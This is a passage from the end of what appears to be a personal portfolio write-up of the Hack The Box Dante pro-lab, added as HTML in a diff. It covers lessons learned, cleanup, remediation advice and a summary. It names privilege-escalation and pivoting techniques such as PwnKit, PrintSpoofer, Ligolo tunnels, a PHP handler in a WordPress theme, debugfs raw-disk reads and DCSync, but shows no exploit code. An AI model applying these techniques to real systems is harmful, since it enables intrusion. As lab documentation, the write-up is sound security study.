+<li>Old Margaret/Frank Slack passwords did not establish live access.</li>
+</ul>
+<hr>
+<h2 id="18-dead-ends-diagnostics-and-lessons"><a href="#18-dead-ends-diagnostics-and-lessons">18. Dead ends, diagnostics and lessons</a></h2>
+<ol>
+<li><strong>Initial WordPress redirect loop:</strong> solved by using the internal virtual-host name in the <code>Host</code> header while keeping the TCP target external. HTTP 404 from a theme hook did not negate PHP execution; inspect the body.</li>
+<li><strong>WPScan false positives and failed requests:</strong> automated success logs were not accepted as proof until a real authenticated browser session worked. Password case mattered.</li>
+<li><strong>FTP PASV breaks in pivots:</strong> anonymous FTP was valid, but PASV advertised a private address; active FTP recovered <code>todo.txt</code>.</li>
+<li><strong>Separate Windows security realms:</strong> SQL native login, Windows local account, and two AD domains must be treated differently. The MSSQL <code>untrusted domain</code> error explains why <code>-windows-auth</code> was wrong for Sophie.</li>
+<li><strong>Jenkins CLI file disclosure was limited:</strong> CVE-2024-23897 provided only leading lines or inaccessible encrypted data; the actual administrative credential came from DC02&#39;s <code>Jenkins.bat</code>.</li>
+<li><strong>DC01 browser history was the real subnet clue:</strong> scanning arbitrary inferred /16 ranges wasn&#39;t necessary. A historical Firefox visit plus DC02&#39;s <code>Note.txt</code> explained the path to the administrative tier.</li>
+<li><strong>Kernel/exploit names are not flags:</strong> NIX05 also had an exploitable-looking BOF binary, but PwnKit was the actual exploit used. NIX06 then proved the alternate sudo-group route separately.</li>
+<li><strong>Process monitoring beats a static cron file:</strong> NIX07 <code>/etc/crontab</code> did not list the password-bearing invocation. <code>pspy</code> caught the root-owned one-minute process with arguments containing Ian&#39;s credentials.</li>
+<li><strong>Group <code>disk</code> is extremely powerful:</strong> Ian read <code>/root/flag.txt</code> through <code>/dev/sda5</code> with <code>debugfs</code>, no root shell required. Raw device permissions bypass the normal filesystem path check.</li>
+<li><strong>Windows service launch errors can mislead:</strong> WS02&#39;s service returned 1053, yet the configured command executed. Verify the created output/proof, not only the service response.</li>
+<li><strong>SYSTEM output redirection and ACLs:</strong> PrintSpoofer returned success but a SYSTEM-created file in Temp was unreadable by the MSSQL service. Pre-creating a world-readable proof file under Public made the output observable.</li>
+<li><strong>Pivot persistence:</strong> a Ligolo agent started interactively over WinRM could terminate when its session closed. A scheduled task maintained DC02&#39;s connection. <code>TUNSETIFF device or resource busy</code> indicates an already-bound TUN, not necessarily a broken route.</li>
+<li><strong>The lab was reset during the investigation:</strong> shell and VPN addresses changed. Old keys, sessions and callback IPs must be verified fresh; avoid implying historical processes are still alive.</li>
+<li><strong>Distinguish an account from a process:</strong> NIX07&#39;s final proof was data access to a root-owned flag, not actual UID0. WEB-NIX01&#39;s SUID <code>find</code> yielded EUID0 with a nonzero real UID.</li>
+</ol>
+<hr>
+<h2 id="19-cleanup-and-remediation"><a href="#19-cleanup-and-remediation">19. Cleanup and remediation</a></h2>
+<h3 id="191-assessment-cleanup-in-scope-assets-only"><a href="#191-assessment-cleanup-in-scope-assets-only">19.1 Assessment cleanup (in-scope assets only)</a></h3>
+<ul>
+<li>Restore the original WordPress <code>404.php</code> file, or revert the theme from a known-good backup; remove the temporary PHP handler.</li>
+<li>Remove the authorized assessment PoC binaries and archives from <code>/tmp</code>, <code>C:\Windows\Temp</code>, and <code>C:\Users\Public</code> after evidence preservation and only when they are no longer needed.</li>
+<li>Stop the Kali HTTP servers (ports 18081 and 18082), reverse-shell listeners, and Ligolo proxy/tunnels.</li>
+<li>Remove the DC02 temporary Ligolo Scheduled Task created during the assessment:</li>
+</ul>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">Stop-ScheduledTask</span> <span class="hljs-literal">-TaskName</span> <span class="hljs-string">&#x27;DanteLab-Ligolo-DC02&#x27;</span> <span class="hljs-literal">-ErrorAction</span> SilentlyContinue
+<span class="hljs-built_in">Unregister-ScheduledTask</span> <span class="hljs-literal">-TaskName</span> <span class="hljs-string">&#x27;DanteLab-Ligolo-DC02&#x27;</span> <span class="hljs-literal">-Confirm</span>:<span class="hljs-variable">$false</span></code></pre></div>
+<ul>
+<li>Restore any Windows service configuration modified during the WS02 test, using its original <code>sc qc</code> baseline. Keep diagnostic timestamps and hashes in the private evidence directory.</li>
+<li>Do not delete system logs or domain data; clean only investigator-created material with the lab rules in mind.</li>
+</ul>
+<h3 id="192-security-recommendations-represented-by-the-flags"><a href="#192-security-recommendations-represented-by-the-flags">19.2 Security recommendations represented by the flags</a></h3>
+<ul>
+<li>Remove passwords from FTP notes, browser-accessible files, batch scripts, SQL notes, Excel workbooks and cron command lines.</li>
+<li>Restrict WordPress theme editing and patch the CMS; prevent the web application account from writing executable PHP into web-root templates.</li>
+<li>Correct SUID binary permission assignments (<code>find</code>), sudoers user-identity edge cases and dangerous group memberships (<code>disk</code>, <code>sudo</code>, <code>lxd</code>).</li>
+<li>Patch OverlayFS/CVE-2023-0386 and polkit/CVE-2021-4034; remove obsolete privilege-escalation surfaces.</li>
+<li>Patch vulnerable Webmin, Druva and Windows SMB components; disable SMBv1 where possible.</li>
+<li>Require Jenkins strong authentication; disable Script Console access for untrusted principals and patch CLI file-read defects.</li>
+<li>Require Kerberos preauthentication for sensitive users; remove unauthorized AD domain-root replication rights; monitor DCSync-like operations.</li>
+<li>Lock down Windows service configuration DACLs; ensure low-privileged accounts cannot replace service paths.</li>
+<li>Limit or remove SeImpersonatePrivilege from accounts that do not require it; monitor abnormal Print Spooler/named-pipe/token behavior.</li>
+<li>Never run administrative jobs with plaintext passwords visible in process arguments; use managed secrets and minimal service accounts.</li>
+</ul>
+<hr>
+<h2 id="closing-summary"><a href="#closing-summary">Closing summary</a></h2>
+<p>The Dante exercise was a chained attack, not a series of unrelated vulnerabilities. The external WordPress compromise furnished the first internal route. SMB artifacts, PHP upload paths, SQL injection, restricted-shell bypasses, AD replication misconfiguration, and Windows token impersonation each contributed local privileges or intelligence. DC01&#39;s browser history uncovered the administrative subnet; DC02&#39;s credentials unlocked Jenkins; NIX06&#39;s plaintext SQL note unlocked SQL01; NIX07&#39;s cron argument leak and <code>disk</code> group allowed the last root flag to be read directly.</p>
+<p><strong>Result reported by the operator: all 27 of 27 HTB Dante flags completed.</strong></p>
+<p><strong>Evidence transparency:</strong> This document is intentionally exhaustive about what survived in the notes and explicit where early exploitation transcripts or one historic flag-to-scoreboard mapping do not survive. It does not invent missing shell transcripts, service commands or the last unrecorded flag mapping.</p>
+</div>
+<nav class="pager" aria-label="More from this section"><a href="/portfolio/writeups/htb-poo/"><small>Previous</small>P.O.O.</a></nav></article>
+</main>
+<footer><p>Raja Haiqal</p><p><a href="https://github.com/Ha1qal">GitHub</a><a href="https://www.linkedin.com/in/raja-haiqal">LinkedIn</a><a href="/portfolio/feed.xml">RSS</a></p></footer>
+</body>
+</html>
